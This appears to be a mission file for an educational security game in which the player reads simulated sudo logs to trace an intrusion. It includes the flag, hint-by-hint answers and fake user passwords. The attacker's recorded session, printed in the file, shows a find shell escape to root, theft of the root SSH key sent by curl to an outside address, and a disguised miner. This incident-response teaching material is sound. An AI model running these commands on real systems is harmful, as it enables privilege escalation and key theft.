@@ -1,0 +1,110 @@
+{
+  "schemaVersion": 1,
+  "id": "paper-trail",
+  "order": 25,
+  "chapter": 6,
+  "difficulty": "medium",
+  "points": 3400,
+  "title": "Paper Trail",
+  "summary": "Someone used the find rule for real. sudo writes everything down – follow the trail.",
+  "briefing": "Now you know **how** root was taken on dottech-build. Vera wants to know **who** did it, and **what they did** as root.\n\nThis time you're on the blue team. sudo writes every command to `/var/log/auth.log`: who ran it, where, as whom and the full command line. The log is long and full of everyday noise, so you'll need `grep`.\n\nSam had also turned on sudo **session recording**: everything typed in a root shell is saved under `/var/log/sudo-io/`, in a folder per user. You can't list that folder – but you can open a user's recordings once you know the name.",
+  "objective": "Find who started a root shell with sudo, and read the recording of what they did.",
+  "debrief": "The trail was all there: among hundreds of everyday `apt update` lines, one sudo command stood out – **max** running `find` with `-exec /bin/sh`. That's the shell escape from the last mission, straight after a login from an address that isn't DotTech's. The session recording showed the rest: a stolen SSH key, the miner installed – and a proof file signed by **gh0st**.\n\nMax wasn't the attacker: gh0st had logged in with Max's reused password. That's how incident response works: the log says *which account*, the rest of the evidence says *who*.\n\nThe lessons: keep sudo logs (and send them to another server, where an attacker can't erase them), record root sessions on important servers – and read the logs, not just keep them. Chapter 6 done!",
+  "flag": "FLAG{p4p3r_tr41l_l34ds_h0m3}",
+  "hints": [
+    "sudo writes every command to `/var/log/auth.log`, with the user and the full command line in `COMMAND=`. Almost all of those lines are routine – look for the one that isn't.",
+    "Run `grep COMMAND /var/log/auth.log | grep -v apt` to hide the routine updates. Then look in `/var/log/sudo-io/<user>/` for that user's recorded session: `ls` the user's folder, then `cat` the file.",
+    "Run `cat /var/log/sudo-io/max/session-0042.log`."
+  ],
+  "skills": [ "grep", "logs", "pipes", "sudo" ],
+  "techniques": [ "audit-trail" ],
+  "mails": [
+    {
+      "trigger": "assigned",
+      "from": "Vera Lind",
+      "role": "Head of Security",
+      "subject": "Who used the find rule?",
+      "body": "Hi {player},\n\nGreat work on Escape Hatch. Now the blue-team half: someone actually used that hole on dottech-build. I want to know which account, and what they did as root.\n\nsudo logs everything, and Sam turned on session recording last month. Mission: **Paper Trail**.\n\nVera"
+    },
+    {
+      "trigger": "solved",
+      "from": "Max Ek",
+      "role": "Intern",
+      "subject": "Re: Who used the find rule?",
+      "body": "Hi {player}. Vera told me. It was my account, but I PROMISE it wasn't me – I was asleep!\n\n…I may have used the same password as on my old gaming forum. Which got hacked. Last year.\n\nI have a password manager now. And two-factor. And a lot of shame.\n\nMax"
+    }
+  ],
+  "fileSystem": {
+    "hostname": "dottech-build",
+    "users": [
+      { "name": "max", "home": "/home/max", "password": "Gam3r-Max-2019!" },
+      { "name": "robin", "home": "/home/robin", "password": "r0b1n-builds-st4ff" }
+    ],
+    "directories": [
+      { "path": "/home/max", "owner": "max", "mode": "700" },
+      { "path": "/home/robin", "owner": "robin", "mode": "700" },
+      { "path": "/var/log/sudo-io", "owner": "root", "mode": "711" },
+      { "path": "/var/log/sudo-io/max", "owner": "root", "mode": "755" },
+      { "path": "/var/log/sudo-io/robin", "owner": "root", "mode": "755" }
+    ],
+    "files": [
+      {
+        "path": "/etc/sudoers",
+        "owner": "root",
+        "mode": "440",
+        "lines": [
+          "# /etc/sudoers",
+          "Defaults        env_reset",
+          "Defaults        log_output, iolog_dir=/var/log/sudo-io/%{user}",
+          "root    ALL=(ALL) ALL",
+          "# REMOVED after the incident – Sam:",
+          "# max, robin  ALL=(root) NOPASSWD: /usr/bin/find"
+        ]
+      },
+      {
+        "path": "/var/log/auth.log",
+        "mode": "644",
+        "generate": {
+          "kind": "authLog",
+          "lines": 1600,
+          "seed": 6062,
+          "inserts": [
+            { "at": 388, "text": "{timestamp} {host} sudo:    robin : TTY=pts/1 ; PWD=/var/www ; USER=root ; COMMAND=/usr/bin/find /var/www/build -name *.log" },
+            { "at": 742, "text": "{timestamp} {host} sudo:    robin : TTY=pts/1 ; PWD=/var/www ; USER=root ; COMMAND=/usr/bin/find /var/www -type d -name cache" },
+            { "at": 1206, "text": "{timestamp} {host} sshd[6612]: Accepted password for max from 198.51.100.66 port 50411 ssh2" },
+            { "at": 1209, "text": "{timestamp} {host} sudo:      max : TTY=pts/3 ; PWD=/home/max ; USER=root ; COMMAND=/usr/bin/find . -exec /bin/sh ; -quit" },
+            { "at": 1210, "text": "{timestamp} {host} sudo: pam_unix(sudo:session): session opened for user root(uid=0) by max(uid=1002)" }
+          ]
+        }
+      },
+      {
+        "path": "/var/log/sudo-io/robin/session-0017.log",
+        "mode": "644",
+        "lines": [
+          "Script started (sudo session for robin as root)",
+          "COMMAND: /usr/bin/find /var/www/build -name *.log",
+          "/var/www/build/compile.log",
+          "/var/www/build/test.log",
+          "Script done"
+        ]
+      },
+      {
+        "path": "/var/log/sudo-io/max/session-0042.log",
+        "mode": "644",
+        "lines": [
+          "Script started (sudo session for max as root)",
+          "COMMAND: /usr/bin/find . -exec /bin/sh ; -quit",
+          "# whoami",
+          "root",
+          "# cat /root/.ssh/id_rsa > /tmp/.k",
+          "# curl -s http://203.0.113.9/k --data-binary @/tmp/.k",
+          "# rm /tmp/.k",
+          "# cp /tmp/x /tmp/.font-unix/kthreadd",
+          "# echo 'gh0st was here – FLAG{p4p3r_tr41l_l34ds_h0m3}' > /root/proof.txt",
+          "# exit",
+          "Script done"
+        ]
+      }
+    ]
+  }
+}
